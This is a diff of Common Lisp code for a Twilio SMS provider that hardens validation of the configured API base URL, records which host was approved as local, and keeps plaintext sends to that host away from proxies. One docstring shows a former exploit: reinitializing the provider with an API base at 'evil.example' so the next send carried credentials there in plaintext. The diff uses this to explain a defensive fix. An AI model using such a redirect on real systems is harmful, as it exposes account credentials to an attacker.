@@ -29,6 +29,18 @@ describing. Hence no URL here but the value itself (#1077).")
    (api-base :initarg :api-base
              :initform +twilio-api-base-default+
              :reader twilio-api-base)
+   (api-base-approved-local
+    :initform nil :reader twilio-api-base-approved-local
+    :documentation
+    "THE HOST of API-BASE, when the check that runs when this provider is initialized resolved it and
+approved it as local, and NIL otherwise. A host rather than T, so that PROXY-ARGUMENTS can refuse
+to apply it to a request for any other host (the review of #1134). It says that
+provider is initialized, so a plaintext send is not handed to a proxy (#1091).
+
+NO INITARG, deliberately. The value is a verdict this code reached, and a caller that could pass
+it could assert that a public host had been approved and have the credentials sent straight to
+it, bypassing an egress proxy. SHARED-INITIALIZE sets it on every initialization, beside the
+check that produces it.")
    (connect-timeout :initarg :connect-timeout
                     :initform *send-connect-timeout*
                     :reader twilio-connect-timeout)
@@ -75,36 +87,56 @@ checked and the string built were different -- and %TWILIO-ENDPOINT appends a pa
 the two are not the same string here either. No input is known to reach the refusal now that the
 shared check rejects everything that could move the host, so it has no test: it is a guard
 against a future change to %TWILIO-ENDPOINT rather than against any base."
-  (let* ((uri (%check-credential-url base
-                                     :setting "Twilio API-BASE"
-                                     :example +twilio-api-base-default+
-                                     :credential "the account SID and auth token"
-                                     :appends-path t))
-         (scheme (quri:uri-scheme uri))
-         (host (quri:uri-host uri))
-         (built (handler-case (quri:uri (%twilio-endpoint base "ACprobe"))
-                  (error () nil))))
-    (unless (and built
-                 (equal (quri:uri-host built) host)
-                 (and (quri:uri-scheme built) (string-equal (quri:uri-scheme built) scheme)))
-      (error 'configuration-error
-             :missing (format nil "a Twilio API-BASE such as ~A. A request built from this value would go to ~S over ~S, which is not the ~S over ~S this check approved."
-                              +twilio-api-base-default+
-                              (and built (quri:uri-host built)) (and built (quri:uri-scheme built))
-                              host scheme)))))
+  (multiple-value-bind (uri approved-local)
+      (%check-credential-url base
+                             :setting "Twilio API-BASE"
+                             :example +twilio-api-base-default+
+                             :credential "the account SID and auth token"
+                             :appends-path t)
+    (let* ((scheme (quri:uri-scheme uri))
+           (host (quri:uri-host uri))
+           (built (handler-case (quri:uri (%twilio-endpoint base "ACprobe"))
+                    (error () nil))))
+      (unless (and built
+                   (equal (quri:uri-host built) host)
+                   (and (quri:uri-scheme built) (string-equal (quri:uri-scheme built) scheme)))
+        (error 'configuration-error
+               :missing (format nil "a Twilio API-BASE such as ~A. A request built from this value would go to ~S over ~S, which is not the ~S over ~S this check approved."
+                                +twilio-api-base-default+
+                                (and built (quri:uri-host built))
+                                (and built (quri:uri-scheme built))
+                                host scheme))))
+    ;; The verdict the check above already made: see TWILIO-API-BASE-APPROVED-LOCAL (#1091).
+    approved-local))
 
-(defmethod shared-initialize :after ((p twilio) slot-names &rest initargs &key &allow-other-keys)
-  "Check the configured URL on EVERY initialization, not only the first.
+(defmethod shared-initialize :around ((p twilio) slot-names &rest initargs
+                                     &key &allow-other-keys)
+  "Check the API base on EVERY initialization, and leave the provider untouched if the check
+refuses (#1092, #1129, #1104).
 
-SHARED-INITIALIZE AND NOT INITIALIZE-INSTANCE. The check used to hang off
-INITIALIZE-INSTANCE :AFTER, which REINITIALIZE-INSTANCE does not call, so
+SHARED-INITIALIZE AND NOT INITIALIZE-INSTANCE, because REINITIALIZE-INSTANCE does not call
+the latter: before the review of #1104,
 
-  (reinitialize-instance (make-instance 'hermes::twilio ...) :api-base \"http://evil.example/x\")
+  (reinitialize-instance <provider> :api-base `http://evil.example/x')
 
-was accepted and the next send carried the credential there in plaintext. SHARED-INITIALIZE runs
-for both, so there is no second door (the review of #1104)."
+was accepted and the next send carried the credential there in plaintext.
+
+AN :AROUND METHOD, and the ordering inside it is %CALL-WITH-URL-CHECK's rather than this
+method's: what is checked is the slot the object ends up with, the verdict is cleared first,
+CALL-NEXT-METHOD runs inside the restoring handler, and a failure puts both the URL and the
+recorded verdict back. That paragraph used to be written out here and in the other provider,
+and each of the four rules in it was a separate review finding; read it where it lives.
+
+The verdict recorded in API-BASE-APPROVED-LOCAL is the host approved as local, used to keep a
+plaintext send to it away from a proxy (#1091)."
   (declare (ignore slot-names initargs))
-  (%check-api-base (twilio-api-base p)))
+  ;; THE ORDERING IS %CALL-WITH-URL-CHECK's, shared with every other provider that checks a
+  ;; configured URL (#1106). It was written out here, and in the other provider, and three
+  ;; reviews in a row found a defect in one copy or the other: the value checked rather than
+  ;; the slot, a verdict left standing beside a URL it was not about, and CALL-NEXT-METHOD
+  ;; outside the restoring handler. #1106 would have made five copies of it.
+  (%call-with-url-check p 'api-base 'api-base-approved-local #'%check-api-base
+                        (lambda () (call-next-method))))
 
 (defun %twilio-endpoint (base sid)
   (format nil "~A/Accounts/~A/Messages.json" base sid))
@@ -130,11 +162,18 @@ for both, so there is no second door (the review of #1104)."
                                            (cons "Body" (sms-text m)))
                             :connect-timeout (twilio-connect-timeout p)
                             :read-timeout (twilio-read-timeout p)))
+         ;; A PLAINTEXT SEND TO A HOST THE CHECK APPROVED AS LOCAL IS NOT HANDED TO A PROXY
+         ;; (#1091). The verdict is bound around the send rather than passed with the request,
+         ;; because a keyword on MAKE-REQUEST was a keyword any caller could pass, for any host
+         ;; (the re-review of #1134).
          (resp (as-delivery :twilio
-                 (send-request
-                  req
-                  (list (add-header "Authorization" (%basic-auth sid token))
-                        (ensure-2xx :twilio)))))
+                 (call-with-approved-local-host
+                  (twilio-api-base-approved-local p)
+                  (lambda ()
+                    (send-request
+                     req
+                     (list (add-header "Authorization" (%basic-auth sid token))
+                           (ensure-2xx :twilio)))))))
          (json (jzon:parse (response-body resp))))
     (make-delivery-result
      :provider :twilio
